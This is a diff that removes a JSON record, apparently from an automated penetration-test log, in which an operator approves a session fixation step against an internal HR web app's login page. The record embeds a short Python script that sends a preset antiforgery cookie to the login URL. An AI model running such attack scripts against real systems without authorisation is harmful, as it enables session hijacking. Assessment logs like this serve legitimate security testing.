@@ -1,9 +1,0 @@
-{
-  "technique": "approval_decision",
-  "target": "/account/login?ReturnUrl=%2F",
-  "command": [
-    "Security Misconfiguration",
-    "Session Fixation"
-  ],
-  "result": "approved with modified params: {'code': \"import requests\\n\\n# Simulating a session fixation attack\\nurl = 'http://hrms-web:8080/account/login'\\n\\n# Setting a custom session cookie\\nsession_cookie = '.AspNetCore.Antiforgery.VyLW6ORzMgk=CfDJ8Hb7EF5RY29Mr4jBiBwjvdMrFMN0K4kYlTHwC-k5YmwB6nJuU_yGqrSeS3amLOLY6fbbHZkvl2JZstsWpsj64JjYPBlvRXAMzklUmf3Cy-2FSjhUFhjgBx_wkvK5ZilxPkzoQlukXosaviuBLbxsiqM'\\n\\n# Trying to log in while maintaining the session cookie\\ncookies = {'.AspNetCore.Antiforgery.VyLW6ORzMgk': session_cookie}\\nresponse = requests.get(url, cookies=cookies)\\nprint(response.text)\"} by operator (req_id=cdeaf297, parameter=None)"
-}
